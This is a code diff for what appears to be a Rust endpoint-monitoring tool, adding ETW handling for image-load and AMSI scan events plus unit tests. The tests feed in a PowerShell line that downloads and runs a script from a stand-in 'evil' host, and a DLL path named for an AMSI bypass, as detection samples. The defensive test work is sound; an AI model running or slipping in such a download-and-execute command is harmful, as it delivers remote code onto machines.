@@ -5,6 +5,28 @@ pub const GUID_KERNEL_FILE: &str = "edd08927-9cc4-4e65-b970-c2560fb5c289";
 pub const GUID_KERNEL_REGISTRY: &str = "70eb4f03-c1de-4f73-a051-33d13d5413bd";
 pub const GUID_KERNEL_NETWORK: &str = "7dd42a49-5329-4832-8dfd-43d979153a88";
 pub const GUID_DNS_CLIENT: &str = "1c95126e-7eea-49a9-a3fe-a378b03ddb4d";
+pub const GUID_AMSI: &str = "2a576b87-09a7-520e-c21a-4942f0271d67";
+
+fn is_baseline_system_dll(summary: &str) -> bool {
+    const BASELINE_DLLS: &[&str] = &[
+        "ntdll.dll",
+        "kernel32.dll",
+        "kernelbase.dll",
+        "ucrtbase.dll",
+        "msvcrt.dll",
+        "vcruntime140.dll",
+        "wow64.dll",
+        "wow64cpu.dll",
+        "wow64win.dll",
+    ];
+    let first = summary.split('|').next().unwrap_or(summary).trim();
+    let file_name = first
+        .rsplit(['\\', '/'])
+        .next()
+        .unwrap_or(first)
+        .to_ascii_lowercase();
+    BASELINE_DLLS.contains(&file_name.as_str())
+}
 
 /// Extract printable UTF-16LE strings (>= 3 ASCII chars) from raw ETW `UserData`.
 pub fn parse_etw_utf16_strings(payload: &[u8]) -> Vec<String> {
@@ -68,6 +90,10 @@ pub fn classify_etw_event(
         GUID_KERNEL_PROCESS => match event_id {
             // ProcessStart (1)
             1 => (EventKind::ProcessStart, summary),
+            // ImageLoad (5) excluding standard OS baseline CRT DLL noise
+            5 if !strings.is_empty() && !is_baseline_system_dll(&summary) => {
+                (EventKind::ProcessStart, format!("image-load: {summary}"))
+            }
             _ => return None,
         },
         GUID_KERNEL_FILE => match event_id {
@@ -90,6 +116,13 @@ pub fn classify_etw_event(
             3006 | 3008 | 3020 => (EventKind::DnsQuery, strings.into_iter().next()?),
             _ => return None,
         },
+        GUID_AMSI => match event_id {
+            // AmsiScanBuffer (1101)
+            1101 if !strings.is_empty() => {
+                (EventKind::ProcessStart, format!("amsi-scan: {summary}"))
+            }
+            _ => return None,
+        },
         _ => return None,
     };
 
@@ -102,7 +135,7 @@ pub fn classify_etw_event(
 #[allow(unsafe_code)]
 mod win_etw {
     use super::{
-        GUID_DNS_CLIENT, GUID_KERNEL_FILE, GUID_KERNEL_NETWORK, GUID_KERNEL_PROCESS,
+        GUID_AMSI, GUID_DNS_CLIENT, GUID_KERNEL_FILE, GUID_KERNEL_NETWORK, GUID_KERNEL_PROCESS,
         GUID_KERNEL_REGISTRY, classify_etw_event,
     };
     use kinedex_protocol::TelemetryEvent;
@@ -302,6 +335,7 @@ mod win_etw {
                 GUID_KERNEL_REGISTRY,
                 GUID_KERNEL_NETWORK,
                 GUID_DNS_CLIENT,
+                GUID_AMSI,
             ] {
                 let guid = guid_from_str(guid_str);
                 let _ = EnableTraceEx2(
@@ -448,6 +482,35 @@ mod tests {
         .unwrap();
         assert_eq!(dns_ev.kind, EventKind::DnsQuery);
         assert_eq!(dns_ev.detail, "c2.kinedex-test.local");
+
+        assert!(
+            classify_etw_event(
+                GUID_KERNEL_PROCESS,
+                5,
+                1234,
+                &utf16_bytes(r"C:\Windows\System32\ntdll.dll"),
+            )
+            .is_none()
+        );
+        let img_ev = classify_etw_event(
+            GUID_KERNEL_PROCESS,
+            5,
+            1234,
+            &utf16_bytes(r"C:\Temp\amsi_bypass_sideload.dll"),
+        )
+        .unwrap();
+        assert_eq!(img_ev.kind, EventKind::ProcessStart);
+        assert!(img_ev.detail.starts_with("image-load:"));
+
+        let amsi_ev = classify_etw_event(
+            GUID_AMSI,
+            1101,
+            1234,
+            &utf16_bytes("IEX (New-Object Net.WebClient).DownloadString('http://evil/s')"),
+        )
+        .unwrap();
+        assert_eq!(amsi_ev.kind, EventKind::ProcessStart);
+        assert!(amsi_ev.detail.starts_with("amsi-scan:"));
     }
 
     #[test]
